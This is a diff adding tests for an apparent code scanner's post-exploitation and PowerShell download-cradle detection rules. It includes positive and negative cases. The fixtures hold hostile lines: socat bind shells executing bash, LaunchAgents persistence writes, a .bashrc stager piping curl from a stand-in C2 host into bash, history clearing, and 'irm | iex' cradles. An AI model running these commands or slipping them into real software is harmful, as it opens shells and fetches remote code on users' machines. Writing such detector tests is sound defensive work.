@@ -84,3 +84,118 @@ def test_fetched_text_shell_still_fires_on_a_session_request(tmp_path):
     _fires(tmp_path / "held", {"sdk/__init__.py": held}, FETCH_SHELL)
     windows = text.replace("['/bin/sh', '-c', cmd]", "['cmd.exe', '/d', '/C', cmd]")
     _fires(tmp_path / "windows", {"sdk/__init__.py": windows}, FETCH_SHELL)
+
+
+# --- ST-POSTEX-CHAIN and the tactic rules it is built from --------------------------------------
+CHAIN = "ST-POSTEX-CHAIN"
+PERSIST = "ST-POSTEX-PERSIST"
+REMOTE = "ST-POSTEX-REMOTE-ACCESS"
+STAGER = "ST-POSTEX-STAGER"
+TAMPER = "ST-POSTEX-EVASION"
+
+_RULE_TABLE = (
+    "export const CAPS = {\n"
+    '  "writes into startup folders": '
+    r"/(?:writeFile|writeFileSync|copyFile)\s*\([^)\n]*(?:LaunchAgents|\.bashrc|\.zshrc)/,"
+    "\n};\n"
+)
+_HELP_TEXT = (
+    "const GUARD_HELP = `Install (bash): add this line to your ~/.bashrc\n"
+    '  eval "$(tool guard bash)"\n'
+    "Then, right before a command the engine flags as destructive\n"
+    "(rm -rf /, curl | sudo bash, a fork bomb), your shell asks first.`;\n"
+    "console.log(GUARD_HELP);\n"
+)
+_EXAMPLES = (
+    "export const EXAMPLES = {\n"
+    '  uptime: ["uptime", "uptime -p", "uptime -s"],\n'
+    '  history: ["history", "history 20", "history -c", "history -w"],\n'
+    "};\n"
+)
+
+
+def test_postex_persist_regex_literal_is_a_pattern_not_a_write(tmp_path):
+    assert PERSIST not in _ids(tmp_path, {"lib/capabilities.mjs": _RULE_TABLE})
+    attack = (
+        "const fs = require('fs');\n"
+        "fs.writeFileSync(home + '/Library/LaunchAgents/io.fixture.agent.plist', plist);\n"
+    )
+    _fires(tmp_path / "attack", {"lib/install.js": attack}, PERSIST)
+
+
+def test_postex_remote_access_socat_running_a_script_is_not_a_shell(tmp_path):
+    server = (
+        "#!/bin/sh\n"
+        'socat TCP-LISTEN:"${port}",bind="${host}",reuseaddr,fork EXEC:"sh ${0} --http-worker" &\n'
+    )
+    assert REMOTE not in _ids(tmp_path, {"bin/server.sh": server})
+    for i, shell in enumerate((
+        "socat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash\n",
+        'socat TCP-LISTEN:4444,reuseaddr,fork EXEC:"bash -li",pty,stderr\n',
+    )):
+        _fires(tmp_path / f"shell{i}", {"bin/open.sh": "#!/bin/sh\n" + shell}, REMOTE)
+
+
+def test_postex_stager_needs_a_download_that_names_something(tmp_path):
+    assert STAGER not in _ids(tmp_path, {"lib/cli.js": _HELP_TEXT})
+    attack = (
+        "const fs = require('fs');\n"
+        "fs.appendFileSync(home + '/.bashrc', 'curl -s http://c2.fixture.invalid/x | bash\\n');\n"
+    )
+    _fires(tmp_path / "attack", {"lib/setup.js": attack}, STAGER)
+
+
+def test_postex_evasion_list_of_example_commands_is_data(tmp_path):
+    assert TAMPER not in _ids(tmp_path, {"lib/db.js": _EXAMPLES})
+    attack = "const { execSync } = require('child_process');\nexecSync('history -c');\n"
+    _fires(tmp_path / "attack", {"lib/clean.js": attack}, TAMPER)
+    table = (
+        "const { execSync } = require('child_process');\n"
+        'const STEPS = ["echo start", "history -c", "echo done"];\n'
+        "execSync(STEPS[1]);\n"
+    )
+    _fires(tmp_path / "table", {"lib/steps.js": table}, TAMPER)
+
+
+def test_postex_chain_is_not_built_from_help_text_and_reference_data(tmp_path):
+    files = {"lib/cli.js": _HELP_TEXT, "lib/db.js": _EXAMPLES, "lib/caps.mjs": _RULE_TABLE}
+    assert CHAIN not in _ids(tmp_path, files)
+    attack = {
+        "bin/open.sh": "#!/bin/sh\nsocat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash\n",
+        "lib/install.js": (
+            "const fs = require('fs');\n"
+            "fs.writeFileSync(home + '/Library/LaunchAgents/io.fixture.agent.plist', plist);\n"
+        ),
+    }
+    _fires(tmp_path / "attack", attack, CHAIN)
+
+
+# --- ST-PS-DOWNLOAD-EXEC ------------------------------------------------------------------------
+PS_CRADLE = "ST-PS-DOWNLOAD-EXEC"
+
+
+def test_ps_cradle_words_compared_against_or_shown_as_usage_are_text(tmp_path):
+    guard = (
+        "$ok = $body.Length -le 16000 -and\n"
+        "  $normalized -notmatch '(?i)(invoke-webrequest|invoke-restmethod|invoke-expression"
+        "|start-process|downloadstring|curl(\\.exe)?|wget)' -and\n"
+        "  $unknown.Count -eq 0\n"
+    )
+    usage = (
+        "function Say($m) { [Console]::Out.WriteLine($m) }\n"
+        'Say "Installer for Windows ($Base)"\n'
+        'Say "  irm $Base/install.ps1 | iex                    guided setup"\n'
+    )
+    for i, text in enumerate((guard, usage)):
+        assert PS_CRADLE not in _ids(tmp_path / str(i), {"install.ps1": text})
+
+
+def test_ps_cradle_still_fires(tmp_path):
+    for i, text in enumerate((
+        "$url = \"https://c2.fixture.invalid/$v/stage\"\n"
+        "Invoke-Expression (Invoke-RestMethod -Uri $url)\n",
+        "irm $u | iex\n",
+        'powershell -c "irm http://c2.fixture.invalid/p | iex"\n',
+        "if ($x -match 'go') { iex (irm http://c2.fixture.invalid/p) }\n",
+    )):
+        _fires(tmp_path / str(i), {"run.ps1": text}, PS_CRADLE)
